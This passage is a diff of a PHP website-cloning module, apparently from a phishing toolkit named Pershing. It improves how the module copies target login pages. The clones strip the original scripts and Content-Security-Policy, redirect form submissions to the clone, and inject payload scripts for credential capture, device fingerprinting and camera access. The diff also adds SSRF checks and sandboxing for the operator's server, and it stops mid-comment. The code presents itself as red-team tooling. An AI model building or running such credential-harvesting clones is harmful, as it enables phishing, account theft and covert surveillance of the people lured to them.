@@ -8,21 +8,29 @@
  *       ['device-info', 'camera']        // payload modules to inject
  *   );
  *
- * Returns ['ok' => bool, 'errors' => string[]].
+ * Returns ['ok' => bool, 'errors' => string[], 'render_mode' => string].
  *
  * Behaviour:
- *   • Downloads the target HTML and its directly-referenced assets
- *     (<link rel=stylesheet>, <script src>, <img src>).
+ *   • Renders the target in headless Chrome (so SPAs clone correctly), then
+ *     downloads its referenced assets (stylesheets, icons, images incl.
+ *     srcset/lazy, <source>, <use>, poster, object/embed, and url()/@import
+ *     inside CSS and inline styles).
  *   • Rewrites those references to local paths inside ./assets/.
- *   • Adds <base href="..."> so anything we didn't download still
+ *   • Adds an absolute <base href="..."> so anything we didn't download still
  *     resolves to the original site instead of breaking.
+ *   • Rewrites <form action> / formaction to the clone's own URL so a native
+ *     submit can't silently POST to the real origin (capture is client-side).
  *   • Injects /assets/payloads/<module>.js for each requested capability,
  *     plus a small bootstrap that exposes the target slug to those scripts.
  *
  * Hard limits (defensive defaults):
- *   • 50 asset downloads per page
- *   • 5 MB per asset
+ *   • 200 asset downloads per page  (CLONER_MAX_ASSETS)
+ *   • 5 MB per asset                (enforced mid-download, not just after)
  *   • 12 s timeout per fetch
+ *
+ * Fetches are SSRF-guarded: private / reserved / loopback / link-local
+ * destinations are refused, and redirects are followed hop-by-hop with the
+ * same check applied to every hop.
  *
  * This is meant for authorized red-team / pentesting work only.
  */
@@ -31,6 +39,7 @@ const CLONER_USER_AGENT          = 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15
 const CLONER_TIMEOUT             = 12;
 const CLONER_MAX_ASSET_BYTES     = 5 * 1024 * 1024;
 const CLONER_MAX_ASSETS          = 200;
+const CLONER_MAX_REDIRECTS       = 5;
 const CLONER_RENDER_BUDGET_MS    = 20000;  // virtual-time-budget for headless render (SPAs need 15–20s)
 const CLONER_RENDER_TIMEOUT_SEC  = 35;     // hard timeout on the chrome subprocess
 
@@ -47,11 +56,16 @@ const CLONER_RENDER_TIMEOUT_SEC  = 35;     // hard timeout on the chrome subproc
  *                                them back to the original site. When null,
  *                                falls back to relative paths (works only
  *                                if the page is served at "/<slug>/").
- * @return array{ok:bool, errors:string[]}
+ * @return array{ok:bool, errors:string[], render_mode:string}
  */
 function cloner_clone(string $url, string $target_dir, array $payloads, ?string $public_origin = null): array {
     $errors = [];
     $slug   = basename($target_dir);
+
+    // SSRF guard on the target itself — refuse internal/reserved addresses.
+    if (!cloner_url_is_safe($url)) {
+        return ['ok' => false, 'errors' => ['refusing to fetch a private/reserved/loopback/link-local or unresolvable address'], 'render_mode' => 'http'];
+    }
 
     // Try a real browser render first — this is what makes SPAs (React, Vue,
     // Inertia, vanilla fetch-based) clone correctly. Without rendering, the
@@ -69,7 +83,7 @@ function cloner_clone(string $url, string $target_dir, array $payloads, ?string 
         if ($rendered['error'] !== null) $errors[] = 'render: ' . $rendered['error'];
         [$http_body, , $http_err] = cloner_http_get($url);
         if ($http_body === null) {
-            return ['ok' => false, 'errors' => array_merge($errors, ['fetch failed: ' . $http_err])];
+            return ['ok' => false, 'errors' => array_merge($errors, ['fetch failed: ' . $http_err]), 'render_mode' => 'http'];
         }
         $body = $http_body;
     }
@@ -86,7 +100,7 @@ function cloner_clone(string $url, string $target_dir, array $payloads, ?string 
     // it back out below so saveHTML() doesn't emit an xml prolog as the first
     // line of every clone.
     if (!class_exists('DOMDocument')) {
-        return ['ok' => false, 'errors' => ['php-xml extension is missing — run: apt install php-xml'], 'render_mode' => 'http'];
+        return ['ok' => false, 'errors' => ['php-xml extension is missing — run: apt install php-xml'], 'render_mode' => $render_mode];
     }
 
     $doc = new DOMDocument();
@@ -101,25 +115,31 @@ function cloner_clone(string $url, string $target_dir, array $payloads, ?string 
         }
     }
 
-    // Strip ALL <script> tags from the source page. Rationale: SPA bundles
-    // (and many inline scripts) hardcode API paths like `/react/api/login`
-    // that won't exist on our domain — running them would just produce
-    // network errors. The DOM has already been fully rendered by Chrome,
-    // so the page still looks identical without re-running the JS.
-    // Our own payloads are injected AFTER this strip.
+    // Strip ALL <script> tags (and CSP / meta-refresh) from the source page.
+    // Rationale: SPA bundles hardcode API paths like `/react/api/login` that
+    // won't exist on our domain — running them would just produce network
+    // errors. The DOM has already been fully rendered by Chrome, so the page
+    // still looks identical without re-running the JS. Our own payloads are
+    // injected AFTER this strip. NOTE: this is why JS-driven multi-step login
+    // flows (e.g. Google identifier-first) cannot present their second step in
+    // a static clone — that case needs proxy mode, not the cloner.
     cloner_strip_scripts($doc);
 
-    // <base href> so anything we don't download (fonts, background images
-    // referenced from inline CSS, etc.) still resolves to the original site.
+    // Absolute <base href> so anything we don't download (fonts, background
+    // images referenced from inline CSS, etc.) still resolves to the origin.
     cloner_inject_base($doc, $url);
 
+    // Keep native form submits from silently POSTing to the real origin
+    // (through <base href>). Capture is handled client-side by credentials.js.
+    cloner_neutralize_forms($doc, $public_origin, $slug);
+
     $downloaded = 0;
-    $css_origin_map = [];
-    cloner_rewrite_assets($doc, $url, $target_dir, $slug, $public_origin, "img",  "src",  $downloaded, $errors);
-    cloner_rewrite_assets($doc, $url, $target_dir, $slug, $public_origin, "link", "href", $downloaded, $errors, ['stylesheet','icon','shortcut icon'], $css_origin_map);
+    $cache = [];            // abs-url => local public url  (de-dupes downloads)
+    $css_origin_map = [];   // local .css filename => its original absolute url
+    cloner_rewrite_all_assets($doc, $url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
 
     // Rewrite url() in inline style attributes (background-image etc.)
-    cloner_rewrite_inline_style_urls($doc, $url, $target_dir, $slug, $public_origin, $downloaded, $errors);
+    cloner_rewrite_inline_style_urls($doc, $url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache);
 
     // Save the rewritten HTML, then inline our payloads via string injection.
     // We can't use DOMDocument for the script tags because:
@@ -131,15 +151,22 @@ function cloner_clone(string $url, string $target_dir, array $payloads, ?string 
     // Inlining sidesteps both problems and makes each clone self-contained.
     $html = $doc->saveHTML();
     if ($html === false) {
-        return ['ok' => false, 'errors' => ['failed to render HTML']];
+        return ['ok' => false, 'errors' => array_merge($errors, ['failed to render HTML']), 'render_mode' => $render_mode];
     }
 
-    $html = cloner_inject_payload_html($html, $payloads, $url, '');
+    $html = cloner_inject_payload_html($html, $payloads, $url, '', $errors);
 
-    file_put_contents($target_dir . '/index.html', $html, LOCK_EX);
+    if (file_put_contents($target_dir . '/index.html', $html, LOCK_EX) === false) {
+        return ['ok' => false, 'errors' => array_merge($errors, ['failed to write index.html']), 'render_mode' => $render_mode];
+    }
 
-    // Post-process downloaded CSS: rewrite url() for fonts/images.
-    cloner_postprocess_css_files($target_dir, $slug, $public_origin, $downloaded, $errors, $css_origin_map);
+    // Post-process downloaded CSS: rewrite url()/@import for fonts/images and
+    // follow nested @imports until no new CSS appears.
+    cloner_postprocess_css_files($target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
+
+    if ($downloaded >= CLONER_MAX_ASSETS) {
+        $errors[] = 'asset budget (' . CLONER_MAX_ASSETS . ') reached — some assets may still load from the origin site';
+    }
 
     // Stash the render mode so the operator can see how the clone was made.
     @file_put_contents($target_dir . '/.render-mode', $render_mode, LOCK_EX);
@@ -193,7 +220,6 @@ function cloner_render_with_chrome(string $url): array {
 
     $base_args = [
         '--disable-gpu',
-        '--no-sandbox',
         '--disable-dev-shm-usage',
         '--hide-scrollbars',
         '--no-first-run',
@@ -203,6 +229,13 @@ function cloner_render_with_chrome(string $url): array {
         '--user-agent=' . CLONER_USER_AGENT,
         '--dump-dom',
     ];
+
+    // --no-sandbox is only required when running as root (Chrome refuses the
+    // sandbox there). Everywhere else, keep the sandbox on — we are rendering
+    // a potentially hostile page. Run Pershing as a non-root user in prod.
+    if (function_exists('posix_getuid') && posix_getuid() === 0) {
+        array_unshift($base_args, '--no-sandbox');
+    }
 
     $attempts = [
         ['--headless=new', '--virtual-time-budget=' . CLONER_RENDER_BUDGET_MS],
@@ -245,7 +278,10 @@ function cloner_has_timeout_cmd(): bool {
 /**
  * Remove every <script> tag from the document. Called before payload
  * injection so the original page's JS can't run alongside our hooks.
- * Returns the number of nodes removed.
+ * Also strips <meta http-equiv="content-security-policy"> (so our inline
+ * payloads aren't blocked) and <meta http-equiv="refresh"> (so the clone
+ * can't bounce the visitor to the real origin).
+ * Returns the number of <script> nodes removed.
  */
 function cloner_strip_scripts(DOMDocument $doc): int {
     $count = 0;
@@ -257,10 +293,10 @@ function cloner_strip_scripts(DOMDocument $doc): int {
         }
     }
 
-    // Strip <meta http-equiv="Content-Security-Policy"> so the original
-    // site's CSP cannot block our injected inline payload scripts.
     foreach (iterator_to_array($doc->getElementsByTagName('meta')) as $meta) {
-        if ($meta->parentNode !== null && strtolower(trim($meta->getAttribute('http-equiv') ?? '')) === 'content-security-policy') {
+        if ($meta->parentNode === null) continue;
+        $equiv = strtolower(trim((string) $meta->getAttribute('http-equiv')));
+        if ($equiv === 'content-security-policy' || $equiv === 'refresh') {
             $meta->parentNode->removeChild($meta);
         }
     }
@@ -269,89 +305,162 @@ function cloner_strip_scripts(DOMDocument $doc): int {
 }
 
 /* ------------------------------------------------------------------ *
+ *  SSRF guard
+ * ------------------------------------------------------------------ */
+
+/**
+ * True unless $host resolves (or already is) a private / reserved / loopback
+ * / link-local address. Unresolvable hosts are treated as unsafe. Results are
+ * cached per-host for the lifetime of the request.
+ *
+ * NOTE: this is a pre-flight check; it does not defend against DNS-rebinding
+ * (TOCTOU between this lookup and curl's own). Good enough as a guardrail for
+ * operator-supplied URLs and asset hosts; proxy mode would need stronger.
+ */
+function cloner_host_is_safe(string $host): bool {
+    static $cache = [];
+    $host = trim($host, "[]");
+    if ($host === '') return false;
+    if (isset($cache[$host])) return $cache[$host];
+
+    if (filter_var($host, FILTER_VALIDATE_IP)) {
+        $ips = [$host];
+    } else {
+        $ips = [];
+        $v4 = @gethostbynamel($host);
+        if (is_array($v4)) $ips = array_merge($ips, $v4);
+        $aaaa = @dns_get_record($host, DNS_AAAA);
+        if (is_array($aaaa)) {
+            foreach ($aaaa as $r) {
+                if (!empty($r['ipv6'])) $ips[] = $r['ipv6'];
+            }
+        }
+        if (!$ips) return $cache[$host] = false;
+    }
+
+    foreach ($ips as $ip) {
+        if (!filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_NO_PRIV_RANGE | FILTER_FLAG_NO_RES_RANGE)) {
+            return $cache[$host] = false;
+        }
+    }
+    return $cache[$host] = true;
+}
+
+/** True if $url is http(s) and its host is not a private/reserved address. */
+function cloner_url_is_safe(string $url): bool {
+    $scheme = strtolower((string) parse_url($url, PHP_URL_SCHEME));
+    if ($scheme !== 'http' && $scheme !== 'https') return false;
+    $host = (string) parse_url($url, PHP_URL_HOST);
+    if ($host === '') return false;
+    return cloner_host_is_safe($host);
+}
+
+/* ------------------------------------------------------------------ *
  *  HTTP
  * ------------------------------------------------------------------ */
 
 /**
- * GET via cURL. Follows redirects.
+ * Core fetch. Follows redirects manually so the SSRF check runs on every hop,
+ * and aborts mid-download once $max_bytes is exceeded (so a huge asset can't
+ * exhaust memory). $max_bytes <= 0 means "no cap" (used for the HTML page).
+ *
+ * @return array{0: ?string, 1: string, 2: string, 3: string}  [body, final_url, content_type, error]
+ */
+function cloner_curl_fetch(string $url, bool $binary, int $max_bytes): array {
+    $final = $url;
+    $ctype = '';
+    $redirects = 0;
+
+    while (true) {
+        if (!filter_var($url, FILTER_VALIDATE_URL)) return [null, $final, $ctype, 'invalid URL'];
+        if (!cloner_url_is_safe($url))              return [null, $final, $ctype, 'blocked host (private/reserved or unresolvable)'];
+
+        $ch = curl_init($url);
+        $opts = [
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_FOLLOWLOCATION => false,                       // we follow manually (SSRF re-check per hop)
+            CURLOPT_CONNECTTIMEOUT => CLONER_TIMEOUT,
+            CURLOPT_TIMEOUT        => CLONER_TIMEOUT,
+            CURLOPT_USERAGENT      => CLONER_USER_AGENT,
+            CURLOPT_SSL_VERIFYPEER => true,
+            CURLOPT_SSL_VERIFYHOST => 2,
+            CURLOPT_ENCODING       => '',
+            CURLOPT_PROTOCOLS      => CURLPROTO_HTTP | CURLPROTO_HTTPS,
+        ];
+        if ($max_bytes > 0) {
+            $opts[CURLOPT_MAXFILESIZE]      = $max_bytes;          // aborts when Content-Length says it's too big
+            $opts[CURLOPT_BUFFERSIZE]       = 65536;
+            $opts[CURLOPT_NOPROGRESS]       = false;
+            $opts[CURLOPT_PROGRESSFUNCTION] = function ($res, $dltotal, $dlnow) use ($max_bytes) {
+                // non-zero return aborts — covers servers that omit Content-Length
+                return ($dltotal > $max_bytes || $dlnow > $max_bytes) ? 1 : 0;
+            };
+        }
+        if (!$binary) {
+            $opts[CURLOPT_HTTPHEADER] = [
+                'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+                'Accept-Language: en-US,en;q=0.9',
+            ];
+        }
+        curl_setopt_array($ch, $opts);
+
+        $body = curl_exec($ch);
+        $http = (int) curl_getinfo($ch, CURLINFO_HTTP_CODE);
+        $ctype = (string) curl_getinfo($ch, CURLINFO_CONTENT_TYPE);
+        $loc  = (string) curl_getinfo($ch, CURLINFO_REDIRECT_URL);
+        $err  = curl_error($ch);
+        unset($ch);   // not curl_close(): deprecated since PHP 8.0/8.5 and noisy
+
+        if ($http >= 300 && $http < 400 && $loc !== '') {
+            if (++$redirects > CLONER_MAX_REDIRECTS) return [null, $final, $ctype, 'too many redirects'];
+            $url   = $loc;
+            $final = $loc;
+            continue;
+        }
+
+        if ($body === false)                                return [null, $final, $ctype, $err ?: 'curl error'];
+        if ($http >= 400)                                   return [null, $final, $ctype, "HTTP $http"];
+        if ($max_bytes > 0 && strlen($body) > $max_bytes)   return [null, $final, $ctype, 'asset too large'];
+        if (strlen($body) === 0)                            return [null, $final, $ctype, 'empty response'];
+
+        return [$body, $final, $ctype, ''];
+    }
+}
+
+/**
+ * GET the HTML page. Follows redirects.
  *
  * @return array{0: ?string, 1: string, 2: string}  [body, final_url, error]
  */
 function cloner_http_get(string $url): array {
-    if (!filter_var($url, FILTER_VALIDATE_URL)) {
-        return [null, $url, 'invalid URL'];
-    }
-
-    $ch = curl_init($url);
-    curl_setopt_array($ch, [
-        CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_FOLLOWLOCATION => true,
-        CURLOPT_MAXREDIRS      => 5,
-        CURLOPT_CONNECTTIMEOUT => CLONER_TIMEOUT,
-        CURLOPT_TIMEOUT        => CLONER_TIMEOUT,
-        CURLOPT_USERAGENT      => CLONER_USER_AGENT,
-        CURLOPT_SSL_VERIFYPEER => true,
-        CURLOPT_SSL_VERIFYHOST => 2,
-        CURLOPT_ENCODING       => '',
-        CURLOPT_HTTPHEADER     => [
-            'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-            'Accept-Language: en-US,en;q=0.9',
-        ],
-    ]);
-    $body  = curl_exec($ch);
-    $final = curl_getinfo($ch, CURLINFO_EFFECTIVE_URL) ?: $url;
-    $http  = (int) curl_getinfo($ch, CURLINFO_HTTP_CODE);
-    $err   = curl_error($ch);
-    unset($ch);
-
-    if ($body === false)            return [null, $final, $err ?: 'curl error'];
-    if ($http >= 400)               return [null, $final, "HTTP $http"];
-    if ((int) strlen($body) === 0)  return [null, $final, 'empty response'];
-
-    return [$body, $final, ''];
+    [$body, $final, , $err] = cloner_curl_fetch($url, false, 0);
+    return [$body, $final, $err];
 }
 
 /**
- * Same as cloner_http_get but with a byte cap and binary-safe.
+ * GET an asset with a byte cap, binary-safe.
  *
  * @return array{0: ?string, 1: string}  [bytes, content_type]
  */
 function cloner_http_get_binary(string $url): array {
-    if (!filter_var($url, FILTER_VALIDATE_URL)) return [null, ''];
-
-    $ch = curl_init($url);
-    curl_setopt_array($ch, [
-        CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_FOLLOWLOCATION => true,
-        CURLOPT_MAXREDIRS      => 5,
-        CURLOPT_CONNECTTIMEOUT => CLONER_TIMEOUT,
-        CURLOPT_TIMEOUT        => CLONER_TIMEOUT,
-        CURLOPT_USERAGENT      => CLONER_USER_AGENT,
-        CURLOPT_SSL_VERIFYPEER => true,
-        CURLOPT_SSL_VERIFYHOST => 2,
-        CURLOPT_ENCODING       => '',
-    ]);
-    $body = curl_exec($ch);
-    $http = (int) curl_getinfo($ch, CURLINFO_HTTP_CODE);
-    $type = (string) curl_getinfo($ch, CURLINFO_CONTENT_TYPE);
-    unset($ch);
-
-    if ($body === false || $http >= 400)        return [null, ''];
-    if (strlen($body) > CLONER_MAX_ASSET_BYTES) return [null, ''];
-    return [$body, $type];
+    [$body, , $ctype, ] = cloner_curl_fetch($url, true, CLONER_MAX_ASSET_BYTES);
+    return [$body, $ctype];
 }
 
 /* ------------------------------------------------------------------ *
  *  HTML transformation
  * ------------------------------------------------------------------ */
 
-/** Insert a <base href=...> as the first child of <head>. */
+/** Insert an absolute <base href=...> as the first child of <head>. */
 function cloner_inject_base(DOMDocument $doc, string $url): void {
     $head = $doc->getElementsByTagName('head')->item(0);
     if (!$head) return;
 
-    // Don't add a second base if one already exists.
-    foreach ($head->getElementsByTagName('base') as $existing) return;
+    // Drop any existing <base> (it may be relative or point elsewhere, which
+    // would break asset resolution once the page is served from our host).
+    foreach (iterator_to_array($doc->getElementsByTagName('base')) as $existing) {
+        $existing->parentNode?->removeChild($existing);
+    }
 
     $base = $doc->createElement('base');
     $base->setAttribute('href', $url);
@@ -359,73 +468,185 @@ function cloner_inject_base(DOMDocument $doc, string $url): void {
 }
 
 /**
- * Walk all elements of $tag and rewrite the $attr URL to a local one.
- *
- * The rewritten URL must bypass the page's <base href> (which we inject
- * pointing at the original site so non-downloaded relative URLs — fonts,
- * background images in inline CSS — still resolve). If $public_origin is
- * provided, we write a full absolute URL on Pershing's host. If not,
- * we fall back to a plain "assets/..." relative path which only works when
- * the cloned page is served at "/<slug>/" with a trailing slash AND the
- * <base> resolution doesn't kick in — i.e. legacy/best-effort behaviour.
+ * Rewrite every <form action> (and formaction on submit controls) to the
+ * clone's own URL. Without this, a native submit resolves the action through
+ * our injected <base href> and POSTs the victim's input to the REAL origin.
+ * credentials.js captures client-side regardless; this just stops the leak.
  */
-function cloner_rewrite_assets(
+function cloner_neutralize_forms(DOMDocument $doc, ?string $public_origin, string $slug): void {
+    $self = $public_origin !== null ? rtrim($public_origin, '/') . '/' . $slug : '';
+
+    foreach (iterator_to_array($doc->getElementsByTagName('form')) as $form) {
+        if ($self !== '') $form->setAttribute('action', $self);
+        else              $form->removeAttribute('action');   // empty => submits to current doc (the clone)
+    }
+
+    $xpath = new DOMXPath($doc);
+    foreach (iterator_to_array($xpath->query('//*[@formaction]')) as $el) {
+        if ($self !== '') $el->setAttribute('formaction', $self);
+        else              $el->removeAttribute('formaction');
+    }
+}
+
+/**
+ * Download one asset (de-duped via $cache) and return its local public URL,
+ * or null on failure / budget exhaustion.
+ */
+function cloner_localize_asset(
+    string  $abs,
+    string  $target_dir,
+    string  $slug,
+    ?string $public_origin,
+    int    &$downloaded,
+    array  &$errors,
+    array  &$cache,
+    ?array &$css_origin_map = null
+): ?string {
+    if (isset($cache[$abs])) return $cache[$abs];
+    if ($downloaded >= CLONER_MAX_ASSETS) return null;
+
+    [$bytes, $ctype] = cloner_http_get_binary($abs);
+    if ($bytes === null) {
+        $errors[] = "skipped {$abs}";
+        return null;
+    }
+
+    $ext      = cloner_guess_extension($abs, $ctype);
+    $filename = substr(sha1($abs), 0, 12) . ($ext !== '' ? '.' . $ext : '');
+    $relpath  = "assets/{$filename}";
+    $abspath  = $target_dir . '/' . $relpath;
+
+    if (file_put_contents($abspath, $bytes, LOCK_EX) === false) {
+        $errors[] = "failed to write {$relpath}";
+        return null;
+    }
+    $downloaded++;
+
+    $public_url = $public_origin !== null
+        ? rtrim($public_origin, '/') . '/' . $slug . '/' . $relpath
+        : $relpath;
+
+    $cache[$abs] = $public_url;
+    if ($css_origin_map !== null && str_ends_with($filename, '.css')) {
+        $css_origin_map[$filename] = $abs;
+    }
+    return $public_url;
+}
+
+/** Resolve + localize a single element attribute in place. */
+function cloner_rw_attr(
+    DOMElement $node,
+    string     $attr,
+    string     $page_url,
+    string     $target_dir,
+    string     $slug,
+    ?string    $public_origin,
+    int       &$downloaded,
+    array     &$errors,
+    array     &$cache,
+    ?array    &$css_origin_map = null
+): void {
+    $src = trim((string) $node->getAttribute($attr));
+    if ($src === '' || str_starts_with($src, 'data:') || str_starts_with($src, '#')) return;
+    $abs = cloner_resolve_url($src, $page_url);
+    if ($abs === null) return;
+    $local = cloner_localize_asset($abs, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
+    if ($local !== null) $node->setAttribute($attr, $local);
+}
+
+/** Rewrite a srcset-style value ("url 1x, url 2x"), keeping descriptors. */
+function cloner_rw_srcset(
+    string  $value,
+    string  $page_url,
+    string  $target_dir,
+    string  $slug,
+    ?string $public_origin,
+    int    &$downloaded,
+    array  &$errors,
+    array  &$cache
+): ?string {
+    $out = [];
+    $changed = false;
+    foreach (explode(',', $value) as $part) {
+        $part = trim($part);
+        if ($part === '') continue;
+        $seg  = preg_split('/\s+/', $part, 2);
+        $u    = $seg[0];
+        $desc = isset($seg[1]) ? ' ' . $seg[1] : '';
+        if ($u === '' || str_starts_with($u, 'data:')) { $out[] = $part; continue; }
+        $abs = cloner_resolve_url($u, $page_url);
+        if ($abs === null) { $out[] = $part; continue; }
+        $local = cloner_localize_asset($abs, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache);
+        if ($local !== null) { $out[] = $local . $desc; $changed = true; }
+        else                 { $out[] = $part; }
+    }
+    return $changed ? implode(', ', $out) : null;
+}
+
+/**
+ * Walk the document and rewrite every asset-bearing attribute to a local copy:
+ * images (incl. srcset + lazy data-src), media <source>/<video>/<audio>,
+ * <input type=image>, <object>/<embed>, SVG <use>, and <link> (stylesheet,
+ * icon, apple-touch-icon, mask-icon, preloaded style/font/image).
+ */
+function cloner_rewrite_all_assets(
     DOMDocument $doc,
     string      $page_url,
     string      $target_dir,
     string      $slug,
     ?string     $public_origin,
-    string      $tag,
-    string      $attr,
     int        &$downloaded,
     array      &$errors,
-    ?array      $rel_filter = null,
-    ?array     &$css_origin_map = null
+    array      &$cache,
+    array      &$css_origin_map
 ): void {
-    $nodes = iterator_to_array($doc->getElementsByTagName($tag));
-    foreach ($nodes as $node) {
-        if ($downloaded >= CLONER_MAX_ASSETS) return;
-        if (!$node->hasAttribute($attr))      continue;
-
-        if ($rel_filter !== null) {
-            $rel = strtolower(trim((string) $node->getAttribute('rel')));
-            if (!in_array($rel, $rel_filter, true)) continue;
+    // Single-URL attributes.
+    $single = [
+        ['img', 'src'], ['img', 'data-src'],
+        ['source', 'src'],
+        ['video', 'src'], ['video', 'poster'],
+        ['audio', 'src'],
+        ['input', 'src'],                 // type=image
+        ['object', 'data'],
+        ['embed', 'src'],
+        ['use', 'href'], ['use', 'xlink:href'],
+    ];
+    foreach ($single as [$tag, $attr]) {
+        foreach (iterator_to_array($doc->getElementsByTagName($tag)) as $node) {
+            if (!($node instanceof DOMElement) || !$node->hasAttribute($attr)) continue;
+            if ($tag === 'input' && strtolower((string) $node->getAttribute('type')) !== 'image') continue;
+            cloner_rw_attr($node, $attr, $page_url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
         }
+    }
 
-        $src = trim((string) $node->getAttribute($attr));
-        if ($src === '' || str_starts_with($src, 'data:') || str_starts_with($src, '#')) continue;
-
-        $abs = cloner_resolve_url($src, $page_url);
-        if ($abs === null) continue;
-
-        [$bytes, $ctype] = cloner_http_get_binary($abs);
-        if ($bytes === null) {
-            $errors[] = "skipped {$abs}";
-            continue;
+    // srcset-style attributes.
+    $srcsets = [['img', 'srcset'], ['img', 'data-srcset'], ['source', 'srcset']];
+    foreach ($srcsets as [$tag, $attr]) {
+        foreach (iterator_to_array($doc->getElementsByTagName($tag)) as $node) {
+            if (!($node instanceof DOMElement) || !$node->hasAttribute($attr)) continue;
+            $new = cloner_rw_srcset($node->getAttribute($attr), $page_url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache);
+            if ($new !== null) $node->setAttribute($attr, $new);
         }
+    }
 
-        $ext      = cloner_guess_extension($abs, $ctype);
-        $filename = substr(sha1($abs), 0, 12) . ($ext !== '' ? '.' . $ext : '');
-        $relpath  = "assets/{$filename}";
-        $abspath  = $target_dir . '/' . $relpath;
-
-        $public_url = $public_origin !== null
-            ? rtrim($public_origin, '/') . '/' . $slug . '/' . $relpath
-            : $relpath;
-
-        file_put_contents($abspath, $bytes, LOCK_EX);
-        $node->setAttribute($attr, $public_url);
-        $downloaded++;
-
-        if ($css_origin_map !== null && str_ends_with($filename, '.css')) {
-            $css_origin_map[$filename] = $abs;
-        }
+    // <link> — match multi-token rel (e.g. "icon mask-icon", "preload stylesheet").
+    $want = ['stylesheet', 'icon', 'shortcut', 'apple-touch-icon', 'mask-icon'];
+    foreach (iterator_to_array($doc->getElementsByTagName('link')) as $node) {
+        if (!($node instanceof DOMElement) || !$node->hasAttribute('href')) continue;
+        $tokens = preg_split('/\s+/', strtolower(trim((string) $node->getAttribute('rel')))) ?: [];
+        $is_pre = in_array('preload', $tokens, true) || in_array('prefetch', $tokens, true);
+        $as     = strtolower((string) $node->getAttribute('as'));
+        $match  = (bool) array_intersect($tokens, $want)
+               || ($is_pre && in_array($as, ['style', 'font', 'image'], true));
+        if (!$match) continue;
+        cloner_rw_attr($node, 'href', $page_url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
     }
 }
 
 /**
- * Download resources referenced via url() inside a CSS string.
- * Rewrites each url(...) to point to a local copy under assets/.
+ * Rewrite url(...) and @import inside a CSS string, downloading each referenced
+ * resource to a local copy. Newly-downloaded CSS is added to $css_origin_map so
+ * the post-process pass can follow nested @imports.
  */
 function cloner_rewrite_css_urls(
     string  $css,
@@ -434,44 +655,43 @@ function cloner_rewrite_css_urls(
     string  $slug,
     ?string $public_origin,
     int    &$downloaded,
-    array  &$errors
+    array  &$errors,
+    array  &$cache,
+    ?array &$css_origin_map = null
 ): string {
-    return preg_replace_callback(
-        '/url\(\s*([\'"]?)(.+?)\1\s*\)/i',
-        function ($m) use ($css_base_url, $target_dir, $slug, $public_origin, &$downloaded, &$errors) {
+    // @import "x.css";  (string form, no url())
+    $css = preg_replace_callback(
+        '/@import\s+([\'"])(.+?)\1/i',
+        function ($m) use ($css_base_url, $target_dir, $slug, $public_origin, &$downloaded, &$errors, &$cache, &$css_origin_map) {
             $raw = trim($m[2]);
-            if ($downloaded >= CLONER_MAX_ASSETS) return $m[0];
-            if ($raw === '' || str_starts_with($raw, 'data:') || str_starts_with($raw, '#')) return $m[0];
-
+            if ($raw === '' || str_starts_with($raw, 'data:')) return $m[0];
             $abs = cloner_resolve_url($raw, $css_base_url);
             if ($abs === null) return $m[0];
-
-            [$bytes, $ctype] = cloner_http_get_binary($abs);
-            if ($bytes === null) {
-                $errors[] = "css-url skipped {$abs}";
-                return $m[0];
-            }
-
-            $ext      = cloner_guess_extension($abs, $ctype);
-            $filename = substr(sha1($abs), 0, 12) . ($ext !== '' ? '.' . $ext : '');
-            $relpath  = "assets/{$filename}";
-            $abspath  = $target_dir . '/' . $relpath;
-
-            $local_url = $public_origin !== null
-                ? rtrim($public_origin, '/') . '/' . $slug . '/' . $relpath
-                : $relpath;
-
-            file_put_contents($abspath, $bytes, LOCK_EX);
-            $downloaded++;
-            return 'url(' . $m[1] . $local_url . $m[1] . ')';
+            $local = cloner_localize_asset($abs, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
+            return $local !== null ? '@import "' . $local . '"' : $m[0];
         },
         $css
     ) ?? $css;
+
+    // url(...)
+    $css = preg_replace_callback(
+        '/url\(\s*([\'"]?)(.+?)\1\s*\)/i',
+        function ($m) use ($css_base_url, $target_dir, $slug, $public_origin, &$downloaded, &$errors, &$cache, &$css_origin_map) {
+            $raw = trim($m[2]);
+            if ($raw === '' || str_starts_with($raw, 'data:') || str_starts_with($raw, '#')) return $m[0];
+            $abs = cloner_resolve_url($raw, $css_base_url);
+            if ($abs === null) return $m[0];
+            $local = cloner_localize_asset($abs, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache, $css_origin_map);
+            if ($local === null) { $errors[] = "css-url skipped {$abs}"; return $m[0]; }
+            return 'url(' . $m[1] . $local . $m[1] . ')';
+        },
+        $css
+    ) ?? $css;
+
+    return $css;
 }
 
-/**
- * Walk all elements and rewrite url() inside inline style attributes.
- */
+/** Walk all elements and rewrite url() inside inline style attributes. */
 function cloner_rewrite_inline_style_urls(
     DOMDocument $doc,
     string      $page_url,
@@ -479,19 +699,19 @@ function cloner_rewrite_inline_style_urls(
     string      $slug,
     ?string     $public_origin,
     int        &$downloaded,
-    array      &$errors
+    array      &$errors,
+    array      &$cache
 ): void {
     $xpath = new DOMXPath($doc);
     $nodes = $xpath->query('//*[@style]');
     if (!$nodes) return;
 
     foreach ($nodes as $node) {
-        if ($downloaded >= CLONER_MAX_ASSETS) return;
         $style = $node->getAttribute('style');
         if (stripos($style, 'url(') === false) continue;
 
         $rewritten = cloner_rewrite_css_urls(
-            $style, $page_url, $target_dir, $slug, $public_origin, $downloaded, $errors
+            $style, $page_url, $target_dir, $slug, $public_origin, $downloaded, $errors, $cache
         );
         if ($rewritten !== $style) {
             $node->setAttribute('style', $rewritten);
@@ -500,8 +720,10 @@ function cloner_rewrite_inline_style_urls(
 }
 
 /**
- * Post-process downloaded CSS files: rewrite url() inside them so fonts,
